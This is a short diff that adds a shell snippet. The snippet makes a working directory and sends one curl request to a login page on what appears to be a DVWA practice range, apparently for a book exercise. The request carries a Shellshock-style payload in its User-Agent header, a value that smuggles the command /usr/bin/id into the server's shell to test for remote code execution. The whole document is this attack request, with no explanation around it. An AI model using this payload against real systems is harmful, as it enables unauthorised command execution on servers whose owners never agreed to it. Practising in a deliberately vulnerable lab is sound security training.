@@ -1,0 +1,5 @@
+mkdir -p ~/book07
+cd ~/book07
+curl -s -o /dev/null -w "%{http_code}\n" \
+  -A '() { :; }; echo; /usr/bin/id' \
+  https://dvwa.xoc.range/login.php
